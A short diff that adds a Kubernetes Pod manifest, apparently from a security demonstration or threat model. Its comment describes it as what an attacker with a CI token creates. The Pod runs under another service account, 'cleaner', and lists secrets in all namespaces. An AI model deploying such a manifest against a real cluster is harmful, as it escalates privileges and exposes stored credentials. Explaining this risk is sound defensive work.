@@ -1,0 +1,12 @@
+# What an attacker with the ci token creates: a Pod that runs as somebody else.
+apiVersion: v1
+kind: Pod
+metadata:
+  name: borrowed-badge
+spec:
+  serviceAccountName: cleaner
+  restartPolicy: Never
+  containers:
+    - name: app
+      image: registry.k8s.io/kubectl:v1.38.0
+      command: ["kubectl", "get", "secrets", "--all-namespaces"]
